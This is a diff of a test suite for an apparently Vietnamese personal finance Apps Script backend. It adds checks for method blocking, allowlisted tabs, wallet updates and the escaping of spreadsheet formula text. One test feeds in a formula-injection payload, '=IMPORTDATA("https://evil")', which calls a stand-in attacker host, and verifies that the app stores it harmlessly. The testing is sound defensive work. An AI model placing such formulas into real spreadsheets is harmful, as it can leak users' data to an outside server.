@@ -206,7 +206,7 @@ function createMockAppsScriptRuntime(
 // ==================== 1. Code.gs SECURITY, CONFLICT, IDEMPOTENCY, ATOMIC MOVE ====================
 
 describe('apps-script/Code.gs hardening & 2-way sync safety', () => {
-  it('blocks all write/update/delete/move actions via doGet', () => {
+  it('blocks every API action via doGet so query strings never carry financial API traffic', () => {
     const { callGet } = createMockAppsScriptRuntime([
       { name: 'Expenses', rows: [['Date', 'Cat', 'Item', 'Amount', 'BE', 'Credit', 'Note', 'txId']] },
     ]);
@@ -226,8 +226,15 @@ describe('apps-script/Code.gs hardening & 2-way sync safety', () => {
       assert.equal(res.code, 'METHOD_NOT_ALLOWED');
     }
 
-    const pingRes = callGet({ action: 'ping' });
-    assert.equal(pingRes.success, true);
+    for (const action of ['ping', 'syncAll']) {
+      const res = callGet({ action });
+      assert.equal(res.success, false, `doGet must block ${action}`);
+      assert.equal(res.code, 'METHOD_NOT_ALLOWED');
+    }
+
+    const healthRes = callGet({});
+    assert.equal(healthRes.success, true);
+    assert.equal(healthRes.status, 'ok');
   });
 
   it('fails closed when API_SECRET_KEY is absent, placeholder, or too short, and accepts Script Properties first', () => {
@@ -604,6 +611,42 @@ describe('apps-script/Code.gs hardening & 2-way sync safety', () => {
     assert.equal(runtimeWithTab.sheetsMap.get('Check tiền')!.rows[1][2], 1600000);
     assert.equal(runtimeWithTab.sheetsMap.get('Check tiền')!.rows[1][3], 2500000);
     assert.equal(runtimeWithTab.sheetsMap.get('Check tiền')!.rows[2][3], 4000000);
+  });
+
+  it('hardens GET, allowlisted tabs, formula text, normalized blank items, and separate Momo/ZaloPay writes', () => {
+    const { callPost, callGet, sheetsMap } = createMockAppsScriptRuntime([
+      { name: 'Expenses', rows: [['Date', 'Cat', 'Item', 'Amount', 'BE', 'Credit', 'Note', 'txId'], ['10/25/2026', 'Ăn uống', '', 50000, '', '', '', 'legacy']] },
+      { name: 'Income', rows: [['Date', 'Source', 'Description', 'Amount', 'Month', 'txId']] },
+      { name: 'Budget Transfers', rows: [['Date', 'From', 'To', 'Amount', 'Desc', 'Month', 'txId']] },
+      { name: 'Monthly Overview', rows: [['Do not write here']] },
+      { name: 'Check tiền', rows: [['', 'Owner', 'Cash', 'Bank', 'Momo', 'ZaloPay', 'Receivable'], ['', 'Heo', 0, 0, 10, 20, 0], ['', 'Mèo', 0, 0, 30, 40, 0]] },
+    ]);
+
+    assert.equal(callGet({ action: 'syncAll' }).code, 'METHOD_NOT_ALLOWED');
+    assert.equal(callPost({ action: 'appendTransaction', tabName: 'Monthly Overview', record: {} }).code, 'INVALID_TAB');
+    assert.equal(callPost({ action: 'appendBudgetTransfer', tabName: 'Monthly Overview', transfer: {} }).code, 'INVALID_TAB');
+    assert.equal(callPost({ action: 'moveTransaction', fromTab: 'Expenses', toTab: 'Monthly Overview', rowIndex: 2, record: {} }).code, 'INVALID_TAB');
+
+    const append = callPost({ action: 'appendTransaction', tabName: 'Expenses', record: {
+      purchaseDate: '10/26/2026', category: '=IMPORTDATA("https://evil")', purchaseItem: '-50k ăn trưa', amount: 'not-a-number', note: '@note',
+    }});
+    assert.equal(append.success, true);
+    const appended = sheetsMap.get('Expenses')!.rows[2];
+    assert.equal(appended[1], "'=IMPORTDATA(\"https://evil\")");
+    assert.equal(appended[2], "'-50k ăn trưa");
+    assert.equal(appended[3], 0);
+    assert.equal(appended[6], "'@note");
+    assert.match(String(appended[7]), /^tx-/);
+
+    const noFalseConflict = callPost({ action: 'updateTransaction', tabName: 'Expenses', rowIndex: 2, txId: 'legacy', expectedBefore: {
+      purchaseDate: '10/25/2026', category: 'Ăn uống', purchaseItem: '(Không ghi nội dung)', amount: 50000, beCorp: 0, credit: 0, note: '', sheetType: 'Expenses',
+    }, record: { purchaseDate: '10/25/2026', category: 'Ăn uống', purchaseItem: '', amount: 50000 }});
+    assert.equal(noFalseConflict.success, true);
+
+    const wallets = callPost({ action: 'updateCheckTienWallets', tabName: 'Check tiền', walletPatch: { heo: { momo: 111, zalopay: 222 } } });
+    assert.equal(wallets.success, true);
+    assert.equal(sheetsMap.get('Check tiền')!.rows[1][4], 111);
+    assert.equal(sheetsMap.get('Check tiền')!.rows[1][5], 222);
   });
 });
 
